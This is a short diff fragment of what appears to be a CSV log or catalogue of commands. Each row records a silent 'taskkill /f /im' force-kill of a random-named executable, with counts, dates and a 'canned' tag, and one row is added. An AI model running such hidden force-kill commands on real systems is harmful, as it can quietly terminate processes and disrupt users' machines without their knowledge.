 taskkill /f /im we7f3f.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im wef03f.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
+taskkill /f /im wf351f.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wf4f88.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im wf5cfa.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wf6e26.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
